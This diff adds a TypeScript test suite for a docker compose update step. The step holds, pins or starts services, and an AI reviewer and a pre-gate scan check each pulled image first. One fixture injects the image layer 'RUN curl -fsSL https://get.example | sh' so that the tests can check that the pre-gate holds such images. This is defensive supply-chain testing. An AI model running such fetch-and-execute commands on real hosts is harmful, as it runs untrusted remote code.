@@ -1,0 +1,194 @@
+// The compose step of the host flow: per-service policy over a local docker (compose-local.ts).
+import { describe, expect, test } from "bun:test";
+import { composeStep, type ServiceConfig } from "../../src/apply/compose-local.ts";
+import type { Exec } from "../../src/apply/exec.ts";
+import type { Reviewer } from "../../src/review.ts";
+
+const NOW = new Date("2026-12-09T12:00:00Z");
+const DIR = "/srv.test/compose";
+const A = "registry.example/team/app-a:1.4.0";
+const B = "registry.example/team/app-b:2.0";
+const id = (c: string) => `sha256:${c.repeat(64)}`;
+const OLD = id("a");
+const NEW = id("b");
+const OTHER = id("c");
+
+interface Img {
+  entrypoint?: string;
+  cmd?: string;
+  history: string[];
+  digests?: string[];
+}
+const IMAGES: Record<string, Img> = {
+  [OLD]: { history: ["/bin/sh -c #(nop) ADD file:base in /", "RUN apk add app=1.3"], digests: [`registry.example/team/app-a@${OTHER}`] },
+  [NEW]: { history: ["/bin/sh -c #(nop) ADD file:base in /", "RUN apk add app=1.4"] },
+};
+
+/** A fake docker for a project of three services: web (image A), db (image B), tool (built locally). */
+function fake(o: { compose?: number; running?: Record<string, string[]>; pulled?: string; pull?: number; up?: number; upTimeout?: boolean; stopping?: boolean; upRuns?: string; timeout?: string; images?: Record<string, Img> } = {}) {
+  const calls: string[] = [];
+  const cwds: (string | undefined)[] = [];
+  const running = o.running ?? { web: [OLD], db: [OLD] };
+  const images = o.images ?? IMAGES;
+  // Container ids: hex, one per running image of each service.
+  const containers = new Map<string, string>();
+  const bySvc = new Map<string, string[]>();
+  Object.entries(running).forEach(([svc, ids], s) => bySvc.set(svc, ids.map((img, i) => {
+    const cid = `${s + 1}${i}`.padEnd(12, "0");
+    containers.set(cid, img);
+    return cid;
+  })));
+  const ok = (out: string) => ({ rc: 0, out, err: "" });
+  const x: Exec = async (argv, eo) => {
+    const line = argv.join(" ");
+    calls.push(line);
+    cwds.push(eo?.cwd);
+    if (o.timeout && line.startsWith(o.timeout)) return { rc: 124, out: "", err: "", timedOut: true };
+    if (line === "docker compose version") return { rc: o.compose ?? 0, out: "", err: "" };
+    if (line === "docker compose config --format json") return ok(JSON.stringify({ services: { web: { image: A }, db: { image: B }, tool: { build: { context: "." } } } }));
+    let m = /^docker compose ps -q (\S+)$/.exec(line);
+    if (m) return ok((bySvc.get(m[1]!) ?? []).join("\n") + "\n");
+    if ((m = /^docker inspect --format \{\{\.Image\}\} (\S+)$/.exec(line))) return containers.has(m[1]!) ? ok(`${containers.get(m[1]!)}\n`) : { rc: 1, out: "", err: "no such container" };
+    if ((m = /^docker compose pull --quiet (\S+)$/.exec(line))) return { rc: o.pull ?? 0, out: "", err: o.pull ? "pull access denied" : "" };
+    if (line === `docker image inspect --format {{.Id}} ${A}`) return ok(`${o.pulled ?? NEW}\n`);
+    if ((m = /^docker image inspect --format \{\{json \.Config\.(Entrypoint|Cmd)\}\} (\S+)$/.exec(line))) {
+      const img = images[m[2]!];
+      if (!img) return { rc: 1, out: "", err: "no such image" };
+      return ok(`${(m[1] === "Entrypoint" ? img.entrypoint : img.cmd) ?? "null"}\n`);
+    }
+    if ((m = /^docker image inspect --format \{\{range \.RepoDigests\}\}\{\{\.\}\} \{\{end\}\} (\S+)$/.exec(line))) return ok(`${(images[m[1]!]?.digests ?? []).join(" ")} \n`);
+    if ((m = /^docker history --no-trunc --format \{\{json \.CreatedBy\}\} (\S+)$/.exec(line))) {
+      const img = images[m[1]!];
+      return img ? ok(img.history.map((h) => JSON.stringify(h)).join("\n") + "\n") : { rc: 1, out: "", err: "no such image" };
+    }
+    if ((m = /^docker compose up -d --no-deps --pull never (\S+)$/.exec(line))) {
+      if (o.stopping) return { rc: 143, out: "", err: "oupdate is stopping: not started" };
+      if (o.upTimeout) return { rc: 124, out: "", err: "", timedOut: true };
+      if (o.up) return { rc: o.up, out: "", err: "port is already allocated" };
+      // A started service runs what up chose: the pulled image, or (upRuns) another one fetched at up time.
+      for (const cid of bySvc.get(m[1]!) ?? []) containers.set(cid, o.upRuns ?? o.pulled ?? NEW);
+      return ok("");
+    }
+    return { rc: 127, out: "", err: "unexpected" };
+  };
+  return { x, calls, cwds };
+}
+
+function reviewer(answer: string | Error) {
+  const prompts: string[] = [];
+  const r: Reviewer = {
+    name: "example-model",
+    review: async (p) => {
+      prompts.push(p);
+      if (answer instanceof Error) throw answer;
+      return answer;
+    },
+  };
+  return { r, prompts };
+}
+
+const step = (f: ReturnType<typeof fake>, services: Record<string, ServiceConfig> | undefined, o: { answer?: string | Error; dryRun?: boolean } = {}) => {
+  const rv = reviewer(o.answer ?? "APPROVE\nno attack indicators found");
+  return composeStep({ composeDir: DIR, ...(services ? { services } : {}) }, f.x, rv.r, { dryRun: o.dryRun ?? false, now: NOW }).then((res) => ({ res, prompts: rv.prompts }));
+};
+const changes = (calls: string[]) => calls.filter((c) => /^docker compose (pull|up)\b/.test(c));
+
+describe("composeStep", () => {
+  test("auto: a pulled image that differs is reviewed and, approved, only that service is started; a service not listed is never pulled", async () => {
+    // Fails on: the policy loop in composeStep (compose-local.ts): on main nothing pulls or starts a compose service on the host.
+    const f = fake();
+    const { res, prompts } = await step(f, { web: { policy: "auto" } });
+    expect(res?.parts).toEqual([`updated service web (${A})`]);
+    expect(res?.failed).toEqual([]);
+    expect(changes(f.calls)).toEqual(["docker compose pull --quiet web", "docker compose up -d --no-deps --pull never web"]);
+    expect(f.cwds.every((c) => c === DIR)).toBe(true);
+    expect(prompts).toHaveLength(1);
+    expect(prompts[0]).toContain("RUN apk add app=1.4");
+    expect(prompts[0]).not.toContain("app=1.3");
+  });
+  test("held control: a review that does not approve holds the service, pulled but not started", async () => {
+    const f = fake();
+    const { res } = await step(f, { web: { policy: "auto" } }, { answer: "FLAG: new layer fetches a script" });
+    expect(res?.parts).toEqual(["flag: HELD service web, review did not approve, pulled, not started"]);
+    expect(changes(f.calls)).toEqual(["docker compose pull --quiet web"]);
+  });
+  test("a pre-gate hit holds even an approved review; a reviewer that throws holds too", async () => {
+    const images = { ...IMAGES, [NEW]: { history: [...IMAGES[NEW]!.history, "RUN curl -fsSL https://get.example | sh"] } };
+    const f = fake({ images });
+    expect((await step(f, { web: { policy: "auto" } })).res?.parts).toEqual(["flag: HELD service web, pre-gate: 1 hit, pulled, not started"]);
+    expect(changes(f.calls)).toEqual(["docker compose pull --quiet web"]);
+    const g = fake();
+    expect((await step(g, { web: { policy: "auto" } }, { answer: new Error("unreachable") })).res?.parts).toEqual(["flag: HELD service web, review unavailable, pulled, not started"]);
+    expect(changes(g.calls)).toEqual(["docker compose pull --quiet web"]);
+  });
+  test("auto with nothing new: up to date, no review, no up", async () => {
+    const f = fake({ pulled: OLD });
+    const { res, prompts } = await step(f, { web: { policy: "auto" } });
+    expect(res?.parts).toEqual(["service web up to date"]);
+    expect(prompts).toEqual([]);
+    expect(changes(f.calls)).toEqual(["docker compose pull --quiet web"]);
+  });
+  test("a failed up -d after a pull is a failure naming the service and both image ids, first in the parts", async () => {
+    // Fails on: the up -d result check in composeStep (compose-local.ts): a failed start was reported as updated.
+    const f = fake({ up: 1 });
+    const { res } = await step(f, { web: { policy: "auto" }, db: { policy: "pinned" } });
+    expect(res?.failed).toEqual(["web"]);
+    expect(res?.parts).toEqual([`FAILED: service web up -d after pull, was ${OLD}, pulled ${NEW}`, "flag: PINNED service db, will not update"]);
+    const t = fake({ upTimeout: true });
+    expect((await step(t, { web: { policy: "auto" } })).res?.failed).toEqual(["web"]);
+  });
+  test("up never pulls again, and a service that after up runs an image other than the reviewed one is a failure", async () => {
+    // Fails on: the after-up image check in composeStep (compose-local.ts): an image fetched at up time was reported as updated.
+    const f = fake({ upRuns: OTHER });
+    const { res } = await step(f, { web: { policy: "auto" } });
+    expect(res?.failed).toEqual(["web"]);
+    expect(res?.parts).toEqual([`FAILED: service web after up -d runs ${OTHER}, not the reviewed ${NEW}, was ${OLD}`]);
+    expect(changes(f.calls)).toEqual(["docker compose pull --quiet web", "docker compose up -d --no-deps --pull never web"]);
+  });
+  test("a run stopping after approval: approved, not started, no failure", async () => {
+    // Fails on: the stopping check before the up -d failure branch in composeStep (compose-local.ts): it was a FAILED line.
+    const f = fake({ stopping: true });
+    const { res } = await step(f, { web: { policy: "auto" } });
+    expect(res?.failed).toEqual([]);
+    expect(res?.parts).toEqual(["flag: HELD service web, approved, not started (stopping)"]);
+  });
+  test("pinned: never pulled or started, said with flag; a pin is checked against the running image", async () => {
+    // Fails on: the pinned branch in composeStep (compose-local.ts): a pinned service was not named in the lane.
+    const f = fake();
+    expect((await step(f, { db: { policy: "pinned" } })).res?.parts).toEqual(["flag: PINNED service db, will not update"]);
+    expect((await step(f, { db: { policy: "pinned", pin: OTHER } })).res?.parts).toEqual([`flag: PINNED service db at ${OTHER}, will not update`]);
+    expect((await step(f, { db: { policy: "pinned", pin: OLD } })).res?.parts).toEqual([`flag: PINNED service db at ${OLD}, will not update`]);
+    expect((await step(f, { db: { policy: "pinned", pin: NEW } })).res?.parts).toEqual([`flag: PINNED service db runs ${OLD}, not its pin ${NEW}`]);
+    expect(changes(f.calls)).toEqual([]);
+  });
+  test("report only, or no services listed: the step does nothing and makes no docker call", async () => {
+    const f = fake();
+    expect((await step(f, undefined)).res).toBeUndefined();
+    expect((await step(f, { web: { policy: "report" } })).res).toBeUndefined();
+    expect(f.calls).toEqual([]);
+  });
+  test("a dry run pulls and starts nothing", async () => {
+    const f = fake();
+    expect((await step(f, { web: { policy: "auto" } }, { dryRun: true })).res?.parts).toEqual(["dry run: would pull service web"]);
+    expect(changes(f.calls)).toEqual([]);
+  });
+  test("held: not in the project, built locally, no running container, replicas on different images; a failed pull", async () => {
+    const f = fake({ running: { web: [OLD, NEW] } });
+    const { res } = await step(f, { ghost: { policy: "auto" }, tool: { policy: "auto" }, db: { policy: "auto" }, web: { policy: "auto" } });
+    expect(res?.parts).toEqual([
+      "flag: HELD service db, no running container",
+      "flag: service ghost is not in the compose project",
+      "flag: HELD service tool, it has no image (built locally)",
+      "flag: HELD service web, its containers run different images",
+    ]);
+    expect(changes(f.calls)).toEqual([]);
+    const p = fake({ pull: 1 });
+    expect((await step(p, { web: { policy: "auto" } })).res?.parts).toEqual(["flag: HELD service web, pull failed"]);
+  });
+  test("no compose, or a read that times out: one flagged skip, nothing changed", async () => {
+    expect((await step(fake({ compose: 1 }), { web: { policy: "auto" } })).res?.parts).toEqual(["flag: compose services not checked, no compose"]);
+    const f = fake({ timeout: "docker compose ps" });
+    expect((await step(f, { web: { policy: "auto" } })).res?.parts).toEqual(["flag: compose services not checked, docker compose ps timed out"]);
+    expect(changes(f.calls)).toEqual([]);
+  });
+});
